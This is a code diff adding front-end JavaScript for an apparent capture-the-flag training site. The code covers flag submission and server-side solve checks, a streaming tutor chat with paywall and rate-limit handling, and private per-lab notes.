+        var pretty = text || '';
+        try { if (data) pretty = JSON.stringify(data, null, 2); } catch (e) {}
+        if (pretty.length > 6000) pretty = pretty.slice(0, 6000) + '\n… (truncated)';
+        var flagged = /HKS\{[^}\n]{1,120}\}/.test(pretty);
+        var cls = (status >= 200 && status < 300) ? 'ok' : (status >= 400 && status < 500 ? 'warn' : 'err');
+        out.innerHTML = '<div class="resp"><div class="rhead"><span class="code ' + cls + '">' + status + '</span>' +
+          '<span>' + (flagged ? '🚩 a flag is in this response' : 'response') + '</span></div>' +
+          '<pre>' + esc(pretty) + '</pre></div>';
+      }
+
+      /* Ask the server whether this account has solved the target yet. The flag only
+         comes back once the server itself recorded the solve — never before. */
+      function proCheckInstance(lab, main, quiet) {
+        pReq('GET', '/api/labs/instance/' + encodeURIComponent(lab.id), null, function (err, status, data) {
+          if (err || !data || !data.ok) return;
+          if (data.solved) {
+            proMarkSolved(lab.id, lab.points, false);
+            proRevealFlag(main, data.flag);
+          } else if (quiet) {
+            proFlagArea(lab, main);
+          }
+        });
+      }
+
+      function proRevealFlag(main, flag) {
+        var inner = main.querySelector('#pro-flag-inner');
+        if (!inner) return;
+        inner.innerHTML = '<div style="font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:13px;color:var(--green);word-break:break-all">' +
+          (flag ? esc(flag) : 'solved — recorded on your account') + '</div>' +
+          '<div style="margin-top:6px;font-size:11px;color:var(--muted)">Recorded server-side against your account, so it counts even if you reload or switch device.</div>';
+      }
+
+      function proFlagArea(lab, main) {
+        var inner = main.querySelector('#pro-flag-inner');
+        if (!inner) return;
+        if (PRO.solved[lab.id]) return proCheckInstance(lab, main, false);
+        inner.innerHTML = '<div class="noteadd">' +
+          '<input id="pro-flag-input" placeholder="HKS{…}" spellcheck="false" autocomplete="off" />' +
+          '<button class="btn" id="pro-flag-send" type="button">Verify flag</button></div>' +
+          '<div id="pro-flag-msg" style="margin-top:8px;font-size:11px;color:var(--muted)">The target scores the solve the moment you pull it off. You can also paste the flag you captured.</div>';
+        var btn = main.querySelector('#pro-flag-send');
+        var inp = main.querySelector('#pro-flag-input');
+        if (btn) btn.addEventListener('click', function () { proSubmitFlag(lab, main); });
+        if (inp) inp.addEventListener('keydown', function (e) { if (e.key === 'Enter') { e.preventDefault(); proSubmitFlag(lab, main); } });
+      }
+
+      function proSubmitFlag(lab, main) {
+        var inp = main.querySelector('#pro-flag-input');
+        var msg = main.querySelector('#pro-flag-msg');
+        if (!inp) return;
+        var v = String(inp.value || '').trim();
+        if (!v) {
+          if (msg) { msg.textContent = 'Paste the flag first.'; msg.style.color = 'var(--amber)'; }
+          return;
+        }
+        if (msg) { msg.textContent = 'Checking…'; msg.style.color = 'var(--muted)'; }
+        pReq('POST', '/api/labs/flag', { labId: lab.id, flag: v }, function (err, status, data) {
+          if (err) {
+            if (msg) { msg.textContent = 'Network error — try again.'; msg.style.color = 'var(--red)'; }
+            return;
+          }
+          if (status === 402) {
+            if (msg) { msg.textContent = (data && data.error) || 'Hakster Labs Pro is required.'; msg.style.color = 'var(--amber)'; }
+            return;
+          }
+          if (data && data.correct) {
+            proMarkSolved(lab.id, data.points || lab.points, false);
+            proRevealFlag(main, v);
+            return;
+          }
+          if (msg) { msg.textContent = 'That flag is not right for this target.'; msg.style.color = 'var(--red)'; }
+        });
+      }
+
+      /* ── tutor chat (SSE) ── */
+      function proChatOpen(lab, main) {
+        var log = main.querySelector('#pro-chat-log');
+        var meta = main.querySelector('#pro-chat-meta');
+        var input = main.querySelector('#pro-chat-in');
+        var send = main.querySelector('#pro-chat-send');
+        if (!log || !input || !send) return;
+        var busy = false;
+
+        function bubble(role, text) {
+          var d = document.createElement('div');
+          d.className = 'msg ' + role;
+          var who = document.createElement('span');
+          who.className = 'who';
+          who.textContent = role === 'user' ? 'you' : 'tutor';
+          d.appendChild(who);
+          var body = document.createElement('span');
+          body.textContent = text || '';
+          d.appendChild(body);
+          log.appendChild(d);
+          log.scrollTop = log.scrollHeight;
+          return body;
+        }
+
+        function finish(body, already) {
+          var d = body.parentNode;
+          d.classList.remove('streaming');
+          if (!already && !d.classList.contains('err') && !String(body.textContent || '').trim()) {
+            d.classList.add('err');
+            body.textContent = 'The tutor returned nothing. Try again.';
+          }
+          busy = false;
+          send.disabled = false;
+          if (meta) meta.textContent = 'Answers stream from our own model. Your flag is never sent to it.';
+        }
+
+        function doSend() {
+          var text = String(input.value || '').trim();
+          if (!text || busy) return;
+          input.value = '';
+          bubble('user', text);
+          var body = bubble('bot', '');
+          body.parentNode.classList.add('streaming');
+          busy = true;
+          send.disabled = true;
+          if (meta) meta.textContent = 'Thinking…';
+
+          fetch(pApi() + '/api/labs/chat', {
+            method: 'POST',
+            headers: pHeaders(true),
+            body: JSON.stringify({ labId: lab.id, message: text })
+          }).then(function (res) {
+            if (!res.ok) {
+              return res.text().then(function (t) {
+                var j = null;
+                try { j = JSON.parse(t); } catch (e) {}
+                var d = body.parentNode;
+                d.classList.remove('streaming');
+                d.className = 'msg err';
+                if (res.status === 402) {
+                  body.textContent = ((j && j.error) || 'Hakster Labs Pro is required for the tutor on this target.') + ' Upgrade at /plans.';
+                  if (meta) meta.textContent = 'Tutor locked on the free tier';
+                } else if (res.status === 429) {
+                  body.textContent = ((j && j.note) || 'Your tutor limit is used up for today.') +
+                    (j && j.limit ? '  (' + j.used + '/' + j.limit + ')' : '');
+                  if (meta) meta.textContent = 'Daily tutor limit reached';
+                } else {
+                  body.textContent = (j && j.error) || ('Tutor error ' + res.status);
+                  if (meta) meta.textContent = 'Tutor unavailable';
+                }
+                busy = false;
+                send.disabled = false;
+              });
+            }
+            if (!res.body || !res.body.getReader) {
+              return res.text().then(function (t) { body.textContent = t; finish(body, false); });
+            }
+            var reader = res.body.getReader();
+            var dec = new TextDecoder();
+            var buf = '';
+            function pump() {
+              return reader.read().then(function (r) {
+                if (r.done) { finish(body, false); return; }
+                buf += dec.decode(r.value, { stream: true });
+                var parts = buf.split('\n\n');
+                buf = parts.pop();
+                for (var i = 0; i < parts.length; i++) {
+                  var lines = parts[i].split('\n');
+                  for (var k = 0; k < lines.length; k++) {
+                    var ln = lines[k];
+                    if (ln.indexOf('data:') !== 0) continue;
+                    var raw = ln.slice(5).trim();
+                    if (!raw || raw === '[DONE]') continue;
+                    var ev = null;
+                    try { ev = JSON.parse(raw); } catch (e) { continue; }
+                    if (ev.type === 'delta' && typeof ev.content === 'string') {
+                      body.textContent += ev.content;
+                      log.scrollTop = log.scrollHeight;
+                    } else if (ev.type === 'error') {
+                      body.parentNode.classList.remove('streaming');
+                      body.parentNode.className = 'msg err';
+                      body.textContent = ev.error || 'Tutor error';
+                    }
+                  }
+                }
+                return pump();
+              });
+            }
+            return pump();
+          }).catch(function (e) {
+            var d = body.parentNode;
+            d.classList.remove('streaming');
+            d.className = 'msg err';
+            body.textContent = 'Tutor request failed: ' + (e && e.message ? e.message : 'network');
+            finish(body, true);
+          });
+        }
+
+        send.addEventListener('click', doSend);
+        input.addEventListener('keydown', function (e) {
+          if (e.key === 'Enter' && !e.shiftKey) { e.preventDefault(); doSend(); }
+        });
+
+        pReq('GET', '/api/labs/chat?labId=' + encodeURIComponent(lab.id), null, function (err, status, data) {
+          if (err || !data || !data.ok) {
+            bubble('bot', 'Hi — I know this target and its lesson, but I will never hand you the flag. Ask me what the endpoint trusts, or what a payload is doing.');
+            return;
+          }
+          var msgs = data.messages || [];
+          for (var i = 0; i < msgs.length; i++) {
+            bubble(msgs[i].role === 'user' ? 'user' : 'bot', msgs[i].body);
+          }
+          if (!msgs.length) {
+            bubble('bot', 'Hi — I know this target and its lesson, but I will never hand you the flag. Ask me what the endpoint trusts, or what a payload is doing.');
+          }
+          log.scrollTop = log.scrollHeight;
+        });
+      }
+
+      /* ── notebook ── */
+      function proNotes(lab, main) {
+        var host = main.querySelector('#pro-note-body');
+        if (!host) return;
+        host.innerHTML = '<div style="padding-bottom:8px;font-size:11.5px;color:var(--muted)">Private notes for this target — saved to your account.</div>' +
+          '<div class="noteadd"><input id="pro-note-in" placeholder="What did you learn here?" autocomplete="off" />' +
+          '<button class="btn ghost" id="pro-note-save" type="button">Save note</button></div>' +
+          '<div id="pro-note-list" style="margin-top:10px;display:flex;flex-direction:column;gap:6px"></div>';
+        var list = host.querySelector('#pro-note-list');
+        var inp = host.querySelector('#pro-note-in');
+        var btn = host.querySelector('#pro-note-save');
+        function row(text) {
+          var d = document.createElement('div');
+          d.style.cssText = 'border:1px solid var(--line);border-radius:8px;padding:8px 10px;font-size:11.5px;color:#c6cdda;background:#0b0b14;word-break:break-word';
+          d.textContent = text;
+          return d;
+        }
+        function render(notes) {
+          list.innerHTML = '';
+          if (!notes.length) {
+            var e = document.createElement('div');
+            e.style.cssText = 'font-size:11px;color:var(--muted)';
+            e.textContent = 'No notes yet.';
+            list.appendChild(e);
+            return;
+          }
+          for (var i = 0; i < notes.length; i++) list.appendChild(row(notes[i].body));
+        }
+        pReq('GET', '/api/labs/notes', null, function (err, status, data) {
+          if (err || !data || !data.ok) { render([]); return; }
+          var mine = (data.notes || []).filter(function (n) { return n.lab_id === lab.id; });
+          render(mine);
+        });
+        if (btn) btn.addEventListener('click', function () {
+          var v = String(inp.value || '').trim();
+          if (!v) return;
+          pReq('POST', '/api/labs/note', { labId: lab.id, body: v }, function (err, status, data) {
+            if (err || !data || !data.ok) return;
+            inp.value = '';
+            if (list.firstChild && list.firstChild.style && list.firstChild.style.color) list.innerHTML = '';
+            list.insertBefore(row(v), list.firstChild);
+          });
+        });
+      }
+
+
+      /* ───────────────────────── boot ───────────────────────── */
+      buildSidebar();
+      renderDashboard();
+      loadCatalog();
+      document.getElementById('reset-all').addEventListener('click', function () {
+        done = {}; saveProgress(); paintScore();
+        if (currentId) openLab(currentId); else renderDashboard();
+      });
+    })();
+    </script>
+  </body>
+</html>
